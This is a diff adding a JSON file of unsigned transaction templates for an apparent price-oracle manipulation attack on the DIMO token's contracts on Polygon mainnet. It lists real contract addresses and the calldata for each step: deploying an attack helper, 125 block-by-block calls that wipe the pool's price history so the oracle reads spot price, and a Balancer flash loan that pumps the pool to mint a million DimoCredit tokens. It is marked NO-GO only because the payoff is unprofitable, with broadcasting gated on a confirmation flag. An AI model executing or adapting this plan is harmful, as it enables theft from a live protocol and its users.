@@ -1,0 +1,75 @@
+{
+  "chain_id": 137,
+  "pinned_block": 99624301,
+  "pin_block_hash": "0x69aa27b039dab7ceaf0103b831a87d57a78ecfcb2c0eecaba1ce2e25c033a1a7",
+  "verdict": "NO-GO - economics: DCX non-transferable, no redemption/DEX exit, realizable value $0; attack burns ~$219",
+  "note": "Unsigned calldata templates for EX-191 at block 99624301. Prefer broadcast/BroadcastDimo.s.sol dry-run (local fork) and only broadcast after CONFIRM_BROADCAST=YES. Fill nonce/gas/fees from RPC; no key or key-bearing URL is stored here.",
+  "contracts": {
+    "WMATIC": "0x0d500B1d8E8eF31E21C99d1Db9A6444d3ADf1270",
+    "DIMO": "0xE261D618a959aFfFd53168Cd07D12E37B26761db",
+    "DIMO_WMATIC_POOL": "0x41e64a5Bc929fA8E6a9C8d7E3b81A13b21Ff3045",
+    "TwapV3": "0x9F69397e4DA560A5189d8cEC1f2c0B6354d48c01",
+    "DimoCredit": "0x7186F9aC35d24c9a4cf1E58a797c04DF1b334322",
+    "BalancerVault": "0xBA12222222228d8Ba445958a75a0704d566BF2C8"
+  },
+  "transactions": [
+    {
+      "step": 1,
+      "name": "Deploy DimoAttackHelper",
+      "from": "<broadcast sender>",
+      "to": null,
+      "value": "0x0",
+      "data": "<creation bytecode from: forge build (out/BroadcastDimo.s.sol/DimoAttackHelper.json) >",
+      "gas": "~1900000",
+      "expected": "helper owner = sender"
+    },
+    {
+      "step": 2,
+      "name": "DimoAttackHelper.fundAndStart()",
+      "from": "<sender>",
+      "to": "<helper address from step 1>",
+      "value": "2000000000000000000000 (2000 POL)",
+      "data": "0x3fe356e2",
+      "gas": "~400000",
+      "expected": "wrap 2000 WMATIC, buy DIMO with 1000 WMATIC, approve pool/DCX"
+    },
+    {
+      "step": 3,
+      "name": "DimoAttackHelper.rotateStep(uint256) x125",
+      "from": "<sender>",
+      "to": "<helper>",
+      "value": "0x0",
+      "data_template": "0x18b955a80000000000000000000000000000000000000000000000000000000000000000",
+      "i_range": "0..124, exactly one call per distinct block (block.timestamp must differ; 125 tick-moving writes overwrite observationCardinality=125 ring)",
+      "gas": "~120000-160000 each",
+      "expected": "after 125 distinct-block calls pool.observe([1800,0]) reverts OLD and TwapV3.getAmountUsdPerToken returns slot0 spot"
+    },
+    {
+      "step": 4,
+      "name": "DimoAttackHelper.fundBuffer()",
+      "from": "<sender>",
+      "to": "<helper>",
+      "value": "2000000000000000000000 (2000 POL)",
+      "data": "0xd1bbd85b",
+      "gas": "~60000",
+      "expected": "wrap 2000 WMATIC working capital for flashloan repayment shortfall"
+    },
+    {
+      "step": 5,
+      "name": "DimoAttackHelper.finalize(uint256 credits=1000000000000000000000000)",
+      "from": "<sender>",
+      "to": "<helper>",
+      "value": "0x0",
+      "data": "0x05261aea00000000000000000000000000000000000000000000d3c21bcecceda1000000",
+      "gas": "~500000",
+      "expected": "Balancer flashLoan 300,000 WMATIC fee 0; pump pool, DimoCredit.mint 1,000,000 DCX to sender, reverse swap, repay 300,000 WMATIC; ~99.7 WMATIC dust remains; NET LOSS ~3900 WMATIC (~$219) and DCX cannot be sold/redeemed"
+    }
+  ],
+  "abort_conditions": [
+    "pool.observationCardinality != 125 or observationCardinalityNext != 125",
+    "observe([1800,0]) still succeeds before finalize (rotation incomplete)",
+    "TwapV3.getAmountUsdPerToken after pump < 100x normal (~$1.00/DIMO)",
+    "any DIMO/WMATIC approval or swap reverts",
+    "NO-GO: do not broadcast for profit; DCX transfer/approve revert and no redemption exists"
+  ]
+}
